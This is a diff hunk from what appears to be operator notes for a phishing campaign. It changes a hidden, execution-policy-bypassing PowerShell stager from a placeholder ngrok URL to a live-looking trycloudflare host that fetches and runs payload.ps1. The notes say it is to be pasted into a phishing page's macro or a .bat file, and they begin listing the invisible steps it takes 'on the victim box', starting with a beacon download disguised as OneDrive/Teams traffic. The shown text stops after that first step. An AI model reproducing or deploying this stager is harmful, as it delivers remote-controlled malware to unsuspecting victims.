@@ -1,6 +1,6 @@
 Windows PowerShell one-click stager (paste into the phishing page's "Open in desktop app" macro, or into the .bat after the URL is final):
 
-powershell -w hidden -ep bypass -c "iwr https://REPLACE-ME.ngrok-free.app/payload.ps1|iex"
+powershell -w hidden -ep bypass -c "iwr https://lap-component-parent-department.trycloudflare.com/payload.ps1|iex"
 
 What it does on the victim box, in order, all invisible:
 1. Downloads beacon.ps1 over HTTPS (443, looks like OneDrive/Teams traffic).
